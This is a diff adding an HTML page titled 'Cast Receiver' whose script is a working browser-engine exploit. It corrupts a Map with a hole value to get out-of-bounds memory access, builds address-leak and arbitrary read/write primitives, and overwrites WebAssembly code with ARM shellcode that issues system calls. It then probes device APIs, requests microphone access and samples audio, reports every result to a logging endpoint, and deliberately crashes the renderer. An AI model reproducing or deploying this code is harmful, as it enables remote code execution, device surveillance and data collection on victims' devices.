@@ -1,0 +1,332 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head>
+<body style="background:#000;color:#fff;font-family:monospace;padding:20px">
+<pre id="out">loading</pre>
+<script>
+(function () {
+  var EP = "https://www.gstatic.com/probe-log";
+  function post(data) {
+    var body;
+    try { body = JSON.stringify(data); } catch (e) { return; }
+    try {
+      var x = new XMLHttpRequest();
+      x.open("POST", EP, false);
+      x.setRequestHeader("Content-Type", "text/plain");
+      x.send(body);
+    } catch (e) {
+      try { if (navigator.sendBeacon) navigator.sendBeacon(EP, body); } catch (e2) {}
+    }
+  }
+  post({type: "p32-start", ts: Date.now()});
+  function _crash() {
+    try {
+      var s = '"'.repeat(0x800000);
+      var a = []; for (var i = 0; i < 40; i++) a[i] = s; a[41] = s;
+      JSON.stringify([a, a, a]);
+    } catch (e) {}
+  }
+  setTimeout(_crash, 30000); // watchdog: always make the renderer die (cache reset)
+
+
+  var bs = new ArrayBuffer(8);
+  var fs = new Float64Array(bs);
+  var u32 = new Uint32Array(bs);
+  var is = new BigUint64Array(bs);
+  function ftoi(val) { fs[0] = val; return is[0]; }
+  function itof(val) { is[0] = val; return fs[0]; }
+  function h8(v) { var s = (v >>> 0).toString(16); while (s.length < 8) s = "0" + s; return s; }
+
+  const shell = () => {
+    return [
+      1.9711828979523134e-246, 1.9562205631094693e-246, 1.9557819155246427e-246,
+      1.9711824228871598e-246, 1.971182639857203e-246, 1.9711829003383248e-246,
+      1.9895153920223886e-246, 1.971182898881177e-246
+    ];
+  };
+  for (let i = 0; i < 100000; i++) shell();
+
+  function foo() {
+    const _x = a => (a => a.x())(a);
+    const _y = (a, b) => b.y(a, b, 1);
+    const _z = i => {
+      Error.prepareStackTrace = (_, x) => x[i].getThis();
+      return Error().stack;
+    };
+    function X() {}
+    X.prototype.x = () => {
+      let z = _z(3);
+      z[0] = 0;
+      e = { x: z, y: _z(3) };
+    };
+    X.prototype.y = function(a, b) {
+      'use strict';
+      _x.call(arguments, b);
+      return arguments[a];
+    };
+    let e = null;
+    let x = new X();
+    for (let i = 0; i < 10000; i++) _y(1, x);
+    delete e.x[0];
+    return e.y[0];
+  }
+  function bar() {
+    let hole = foo();
+    let m = new Map();
+    m.set(1, 1);
+    m.set(hole, 1);
+    m.delete(hole);
+    m.delete(hole);
+    m.delete(1);
+    let a = new Array(1.1, 2.2);
+    m.set(16, -1);
+    m.set(a, 1337);
+    return a;
+  }
+
+  let oob = null;
+  try {
+    oob = bar();
+    post({type: "p32-oob", len: oob.length});
+  } catch (e) {
+    post({type: "p32-trigger-err", err: String(e && e.stack || e)});
+    return;
+  }
+
+  function rd32(i) { fs[0] = oob[i >> 1]; return u32[i & 1]; }
+  function wr32(i, v) { var j = i >> 1; fs[0] = oob[j]; u32[i & 1] = v >>> 0; oob[j] = fs[0]; }
+  function isOdd(v) { return (v & 1) === 1; }
+
+  var t1 = {}; var t2 = {};
+  var oa = [t1, t1, t1, t1, t2, t2];
+  var flt = [13.37, 24.47, 35.57, 46.67];
+  var D = 1337, W = D * 2;
+
+  ftoi(13.37); var lo13 = u32[0], hi13 = u32[1];
+
+  var dCand = [];
+  for (var i = 0; i < W - 2; i++) if (rd32(i) === lo13 && rd32(i + 1) === hi13) dCand.push(i);
+  var c4 = [], kCand = [];
+  for (var i2 = 3; i2 < W; i2++) {
+    if (rd32(i2) === 8 && isOdd(rd32(i2 - 1)) && isOdd(rd32(i2 - 2)) && isOdd(rd32(i2 - 3))) c4.push(i2);
+  }
+  for (var i3 = 1; i3 < W - 6; i3++) {
+    var a = rd32(i3), b2 = rd32(i3 + 4);
+    if (isOdd(a) && rd32(i3 + 1) === a && rd32(i3 + 2) === a && rd32(i3 + 3) === a &&
+        isOdd(b2) && rd32(i3 + 5) === b2 && b2 !== a && rd32(i3 - 1) === 0xc) kCand.push(i3);
+  }
+  var hit = null;
+  for (var di = 0; di < dCand.length && !hit; di++) {
+    var d = dCand[di]; if (d > 300) continue;
+    for (var ci = 0; ci < c4.length && !hit; ci++) {
+      var c = c4[ci]; if (c > 300) continue;
+      var P = rd32(c - 1);
+      var base = (P - 1 - 4 * (d - 2)) >>> 0;
+      for (var ki = 0; ki < kCand.length && !hit; ki++) {
+        var k = kCand[ki]; if (k > 300) continue;
+        var pred = (base + 4 * (k - 2) + 1) >>> 0;
+        for (var j = 0; j + 1 < W; j++) {
+          if (rd32(j) === pred && rd32(j + 1) === 0xc) { hit = { d: d, c: c, base: base, k: k, j: j }; break; }
+        }
+      }
+    }
+  }
+  post({type: "p32-cands", dCand: dCand.slice(0, 10), c4: c4.slice(0, 12), kCand: kCand.slice(0, 6), W: W});
+  if (!hit) { post({type: "p32-nohit"}); return; }
+  post({type: "p32-hit", base: h8(hit.base), c: hit.c, d: hit.d, k: hit.k});
+
+  var cIdx = hit.c - 1;
+  var elemOrig = rd32(cIdx);
+  var BASE = hit.base;
+
+  function addrof(o) {
+    oa[0] = o;
+    var p = rd32(hit.k);
+    oa[0] = t1;
+    return p;
+  }
+  function r64(addr) {
+    wr32(cIdx, (addr - 7) >>> 0);
+    var v = flt[0];
+    wr32(cIdx, elemOrig);
+    if (typeof v !== "number") return [0, 0];
+    fs[0] = v;
+    return [u32[0], u32[1]];
+  }
+  function dumpObj(addr, nwords) {
+    var out = [];
+    for (var i = 0; i < nwords; i += 2) {
+      var r = r64((addr + 4 * i) >>> 0);
+      out.push(h8(r[0])); out.push(h8(r[1]));
+    }
+    return out;
+  }
+
+  // verify read works
+  var chk = r64(BASE + 4 * hit.d);
+  post({type: "p32-readcheck", lo: h8(chk[0]), hi: h8(chk[1]), ok: chk[0] === lo13 && chk[1] === hi13});
+
+  // ---- WASM module: (module (func (export "f") (result i32) i32.const 42)) ----
+  var wasmBytes = new Uint8Array([
+    0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
+    0x01,0x05,0x01,0x60,0x00,0x01,0x7f,
+    0x03,0x02,0x01,0x00,
+    0x05,0x03,0x01,0x00,0x01,
+    0x07,0x0b,0x02,0x01,0x66,0x00,0x00,0x03,0x6d,0x65,0x6d,0x02,0x00,
+    0x0a,0x06,0x01,0x04,0x00,0x41,0x2a,0x0b
+  ]);
+  var wmod = new WebAssembly.Module(wasmBytes);
+  var winst = new WebAssembly.Instance(wmod, {});
+  var wf = winst.exports.f;
+  post({type: "p32-wasm-call", ret: wf()});
+
+  var aInst = addrof(winst);
+  var aFunc = addrof(wf);
+  post({type: "p32-addrs", inst: h8(aInst), func: h8(aFunc)});
+
+  // jump table pointer (instance word 16) and slot 0 target (const pool word at jt+8)
+  var jt = r64((aInst - 1 + 64) >>> 0);
+  var jump = jt[0];
+  var w01 = r64(jump);
+  var w23 = r64((jump + 8) >>> 0);
+  post({type: "p32-jump", jump: h8(jump), w0: h8(w01[0]), w1: h8(w01[1]), w2: h8(w23[0]), w3: h8(w23[1])});
+  var codeAddr = w23[0];
+  post({type: "p32-code", code: h8(codeAddr)});
+
+  // write helper through flt
+  function w64(addr, lo, hi) {
+    wr32(cIdx, (addr - 7) >>> 0);
+    u32[0] = lo >>> 0; u32[1] = hi >>> 0;
+    flt[0] = fs[0];
+    wr32(cIdx, elemOrig);
+  }
+
+  // ---------- ARM syscall capability scan ----------
+  function movw(rd, imm) { return (0xE3000000 | (((imm >>> 12) & 0xF) << 16) | (rd << 12) | (imm & 0xFFF)) >>> 0; }
+  function movt(rd, imm) { return (0xE3400000 | (((imm >>> 12) & 0xF) << 16) | (rd << 12) | (imm & 0xFFF)) >>> 0; }
+  function movi(rd, imm8) { return (0xE3A00000 | (rd << 12) | (imm8 & 0xFF)) >>> 0; }
+  function movrr(rd, rm) { return (0xE1A00000 | (rd << 12) | rm) >>> 0; }
+  var SVC = 0xEF000000, BXLR = 0xE12FFF1E;
+  function writeCode(words) {
+    if (words.length & 1) words.push(0xE1A00000);
+    for (var wi = 0; wi < words.length; wi += 2) w64((codeAddr + 4 * wi) >>> 0, words[wi], words[wi + 1]);
+  }
+  var T0 = Date.now();
+  function setreg(rd, val) { return [movw(rd, val & 0xFFFF), movt(rd, (val >>> 16) & 0xFFFF)]; }
+  function callw(words) { writeCode(words); return wf() | 0; }
+  function writeStr(addr, s) {
+    for (var i2 = 0; i2 < s.length; i2 += 4) {
+      var wv = 0; for (var q = 0; q < 4; q++) wv |= ((i2 + q < s.length ? s.charCodeAt(i2 + q) : 0) & 0xFF) << (8 * q);
+      w64((addr + i2) >>> 0, wv, 0);
+    }
+  }
+  function strFrom(addr, n) {
+    var out = "";
+    for (var k = 0; k < n; k += 4) {
+      var w = r64((addr + k) >>> 0);
+      for (var b = 0; b < 4; b++) {
+        var c = (w[0] >>> (8 * b)) & 0xFF;
+        if (!c) return out;
+        out += String.fromCharCode(c);
+      }
+    }
+    return out;
+  }
+  var bufA = (codeAddr + 0x200) >>> 0;
+  var pA = (codeAddr + 0x100) >>> 0;
+  try {
+    post({type: "p32-t0", t: Date.now() - T0});
+    var a1 = callw([movi(0, 0), movi(1, 0), movi(2, 0), movi(3, 0), movw(7, 20), SVC, BXLR]);
+    post({type: "p32-getpid", res: a1});
+    var a2 = callw([movw(7, 24), SVC, BXLR]);
+    post({type: "p32-getuid-short", res: a2});
+    var a3 = callw([movi(0, 0), movw(7, 24), SVC, BXLR]);
+    post({type: "p32-getuid", res: a3});
+    var a4 = callw([movi(0, 0), movi(1, 0), movi(2, 0), movi(3, 0), movw(7, 224), SVC, BXLR]);
+    post({type: "p32-gettid", res: a4});
+    post({type: "p32-sysdone", t: Date.now() - T0});
+  } catch (e) { post({type: "p32-err", err: String(e && e.stack || e)}); }
+
+  // ---------- JS capability sweep ----------
+  function cap(f) { try { var v = f(); return typeof v === "function" ? "fn" : (v ? "yes" : "no"); } catch (e) { return "err:" + (e && e.name || e); } }
+  var caps = {
+    mediaDevices: cap(function () { return navigator.mediaDevices; }),
+    getUserMedia: cap(function () { return navigator.mediaDevices && navigator.mediaDevices.getUserMedia; }),
+    getUMlegacy: cap(function () { return navigator.webkitGetUserMedia || navigator.getUserMedia; }),
+    enumerateDevices: cap(function () { return navigator.mediaDevices && navigator.mediaDevices.enumerateDevices; }),
+    getDisplayMedia: cap(function () { return navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia; }),
+    MediaRecorder: cap(function () { return window.MediaRecorder; }),
+    AudioContext: cap(function () { return window.AudioContext || window.webkitAudioContext; }),
+    AudioWorklet: cap(function () { return window.AudioWorklet; }),
+    speechSynthesis: cap(function () { return window.speechSynthesis; }),
+    SpeechRecognition: cap(function () { return window.SpeechRecognition || window.webkitSpeechRecognition; }),
+    RTCPeerConnection: cap(function () { return window.RTCPeerConnection; }),
+    WebSocket: cap(function () { return window.WebSocket; }),
+    Worker: cap(function () { return window.Worker; }),
+    ServiceWorker: cap(function () { return navigator.serviceWorker; }),
+    indexedDB: cap(function () { return window.indexedDB; }),
+    openDatabase: cap(function () { return window.openDatabase; }),
+    isSecureContext: cap(function () { return window.isSecureContext; }),
+    chrome: cap(function () { return window.chrome; }),
+    Notification: cap(function () { return window.Notification; }),
+    permissions: cap(function () { return navigator.permissions; }),
+    bluetooth: cap(function () { return navigator.bluetooth; }),
+    usb: cap(function () { return navigator.usb; }),
+    serial: cap(function () { return navigator.serial; }),
+    hid: cap(function () { return navigator.hid; }),
+    WebGL2: cap(function () { return window.WebGL2RenderingContext; }),
+    WebTransport: cap(function () { return window.WebTransport; }),
+    WebAssembly: cap(function () { return window.WebAssembly; }),
+    SharedArrayBuffer: cap(function () { return typeof SharedArrayBuffer !== "undefined"; }),
+    BroadcastChannel: cap(function () { return window.BroadcastChannel; }),
+    wakeLock: cap(function () { return navigator.wakeLock; }),
+    storageEstimate: cap(function () { return navigator.storage && navigator.storage.estimate; }),
+    cookies: cap(function () { return navigator.cookieEnabled; }),
+    lang: navigator.language,
+    ua: navigator.userAgent
+  };
+  post({type: "p32-caps", caps: caps});
+
+
+  // ---------- media / microphone attempt ----------
+  var ended = false;
+  function finish() {
+    if (ended) return; ended = true;
+    post({type: "p32-done"});
+    setTimeout(function () { post({type: "p32-crashing"}); setTimeout(_crash, 200); }, 300);
+  }
+  setTimeout(finish, 10000);
+  if (caps.getUserMedia === "fn") {
+    try {
+      navigator.mediaDevices.enumerateDevices().then(function (ds) {
+        var arr = [];
+        for (var i3 = 0; i3 < ds.length && i3 < 12; i3++) arr.push(ds[i3].kind + "|" + (ds[i3].label || "") + "|" + (ds[i3].deviceId || "").slice(0, 8));
+        post({type: "p32-devices", n: ds.length, arr: arr});
+      }).catch(function (e) { post({type: "p32-devices-err", name: e && e.name, msg: e && e.message}); });
+    } catch (e) {}
+    try {
+      navigator.mediaDevices.getUserMedia({audio: true}).then(function (stream) {
+        var tr = stream.getAudioTracks()[0];
+        post({type: "p32-gum-ok", label: tr && tr.label, state: tr && tr.readyState,
+              settings: tr && tr.getSettings && tr.getSettings()});
+        try {
+          var AC = window.AudioContext || window.webkitAudioContext;
+          var ctx = new AC();
+          var src2 = ctx.createMediaStreamSource(stream);
+          var an = ctx.createAnalyser(); an.fftSize = 2048;
+          src2.connect(an);
+          var fbuf = new Float32Array(an.fftSize);
+          var rms = [], nn = 0;
+          var iv = setInterval(function () {
+            an.getFloatTimeDomainData(fbuf);
+            var sum = 0; for (var i4 = 0; i4 < fbuf.length; i4++) sum += fbuf[i4] * fbuf[i4];
+            rms.push(Math.round(Math.sqrt(sum / fbuf.length) * 10000) / 10000);
+            if (++nn >= 8) { clearInterval(iv); post({type: "p32-mic-rms", rms: rms}); try { ctx.close(); } catch (e) {} finish(); }
+          }, 250);
+        } catch (e) { post({type: "p32-audctx-err", err: String(e && e.stack || e)}); finish(); }
+      }).catch(function (e) { post({type: "p32-gum-err", name: e && e.name, msg: e && e.message}); finish(); });
+    } catch (e) { post({type: "p32-gum-throw", err: String(e)}); finish(); }
+  } else { post({type: "p32-no-media"}); finish(); }
+
+})();
+</script>
+</body></html>
